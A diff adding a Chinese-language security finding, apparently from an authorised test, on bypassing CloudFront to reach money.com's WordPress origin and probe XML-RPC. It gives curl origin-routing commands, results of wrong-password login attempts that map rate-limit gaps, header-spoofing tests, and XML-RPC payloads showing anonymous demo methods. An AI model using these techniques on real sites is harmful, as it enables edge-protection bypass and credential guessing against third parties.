@@ -1,0 +1,58 @@
+修正与补充 wordpress-vip-cloudfront-origin-direct-xmlrpc-ratelimit-bypa 的两点：
+1) 通道：不要再默认 `--noproxy '*'`。同一容器直连 192.0.66.23 时，GET /xmlrpc.php 仍 405（正常），但 POST /xmlrpc.php、POST /wp-login.php 会被源站 nginx 按出口 IP 直接 403（146B 或 548B，0.02s），POST / 却 200。去掉 --noproxy 走平台记录代理（环境变量 HTTPS_PROXY，CONNECT 到 192.0.66.23:443、SNI/Host 仍为 money.com）后同一请求 200 返回正常 WP XML-RPC。
+2) 限速：XML-RPC 并非完全无限速。同一用户名连续 wp.getUsersBlogs 错误口令，第 9 次起返回 faultCode 429 "You have exceeded the login limit.  Please wait a few minutes and try again."（HTTP 仍 200）；wp-login 同用户名第 6 次起返回 200/1380B 同类文案。但 429 是多后端节点各自计数导致的间歇状态：同一用户名数秒内连续请求会在 403/429 之间跳变（15 次中约 1/3 命中 429），实际吞吐被削弱而非封死。
+3) 伪造头无效：X-Forwarded-For / X-Real-IP / X-Client-IP / Forwarded / CF-Connecting-IP 五种都改变不了限速判定。
+4) 写方法鉴权：wp.newPost / wp.editPost / wp.uploadFile / wp.newComment / metaWeblog.* / blogger.* / mt.* / skyword_deletePost（4 参）全部 faultCode 403；仅 demo.sayHello / demo.addTwoNumbers / skyword_version_number 匿名可执行；skyword_post、skyword_newMediaObject、skyword_version、skyword_author、skyword_getTaxonomies、metaWeblog.newMediaObject(0参)、wp.uploadFile(0参) 抛 HTTP 500 "critical error"（PHP ArgumentCountError）。
+5) content.money.com 不在 192.0.66.23 上：以该 Host 直连 /xmlrpc.php 返回空 404，本通道只对 money.com 生效。
+
+6) 匿名可执行方法的完整复现（finding 348，2026-11-11 22:28-22:45 CST 复核）
+前置：先按第 1 点打通源站通道 —— 云边缘对 /xmlrpc.php 直接 404，没打通时下面每一步都会假阴性。
+命令骨架：
+  curl -sk --connect-to money.com:443:192.0.66.23:443 \
+       -H 'Host: money.com' -H 'Content-Type: text/xml' \
+       --data-binary @body.xml https://money.com/xmlrpc.php
+（容器内需走平台记录代理；直连出口 IP 会被源站 nginx 按 IP 拦成 403）
+
+a) 枚举方法面（未认证）
+POST /xmlrpc.php HTTP/2
+Host: money.com
+Content-Type: text/xml
+
+<?xml version="1.0"?><methodCall><methodName>system.listMethods</methodName><params></params></methodCall>
+→ HTTP 200，返回 91 个方法；除 WP 核心方法外还挂着 demo.addTwoNumbers、demo.sayHello 以及 skyword_* 系列，说明生产源站加载了 WordPress 官方示例/demo 插件与第三方（Skyword）插件。
+
+b) 匿名执行，无任何 Cookie / 账号
+POST /xmlrpc.php HTTP/2
+Host: money.com
+Content-Type: text/xml
+
+<?xml version="1.0"?><methodCall><methodName>demo.sayHello</methodName><params><param><value><string>x</string></value></param></params></methodCall>
+→ HTTP 200 <methodResponse><params><param><value><string>Hello!</string></value></param></params></methodResponse>
+
+POST /xmlrpc.php HTTP/2
+Host: money.com
+Content-Type: text/xml
+
+<?xml version="1.0"?><methodCall><methodName>demo.addTwoNumbers</methodName><params><param><value><int>2</int></value></param><param><value><int>3</int></value></param></params></methodCall>
+→ HTTP 200 <methodResponse><params><param><value><int>5</int></value></param></params></methodResponse>
+
+POST /xmlrpc.php HTTP/2
+Host: money.com
+Content-Type: text/xml
+
+<?xml version="1.0"?><methodCall><methodName>skyword_version_number</methodName><params></params></methodCall>
+→ HTTP 200 <methodResponse><params><param><value><string>Array</string></value></param></params></methodResponse>
+（PHP 数组被直接 cast 成字符串 "Array"，调试/示例代码残留的直接指纹）
+
+c) 对照组：写方法确实执行认证检查
+POST /xmlrpc.php HTTP/2
+Host: money.com
+Content-Type: text/xml
+
+<?xml version="1.0"?><methodCall><methodName>wp.newPost</methodName><params><param><value><int>1</int></value></param><param><value><string>probe17032</string></value></param><param><value><string>Wrong!1</string></value></param><param><value><struct><member><name>post_title</name><value><string>p17032</string></value></member><member><name>post_content</name><value><string>x</string></value></member><member><name>post_status</name><value><string>draft</string></value></member></struct></value></param></params></methodCall>
+→ HTTP 200 <fault><value><struct><member><name>faultCode</name><value><int>403</int></value></member><member><name>faultString</name><value><string>Incorrect username or password.</string></value></member></struct></value></fault>
+→ 证明认证逻辑本身有效，demo.* 的匿名可执行是**方法级鉴权缺失 + 示例插件遗留在生产**，不是整站 XML-RPC 无鉴权。
+
+判据：system.listMethods 里出现 demo\.* 且 demo.sayHello 匿名返回 Hello!，即可确认"生产 XML-RPC 未关闭 + 官方示例插件残留"。
+影响面定位（不要夸大）：属于信息面 —— 暴露了不经边缘 WAF 的 XML-RPC 调试面、方法清单与开发遗留代码；单独无法写站或提权，只作为后续利用的落点信息。
+常见假阴性原因：① 没绕边缘，CloudFront 对 /xmlrpc.php 直接 404；② 直连源站被 nginx 按出口 IP 403（改走记录代理）；③ Host 选错（如 content.money.com 等子域不在该源站，返回空 404）。
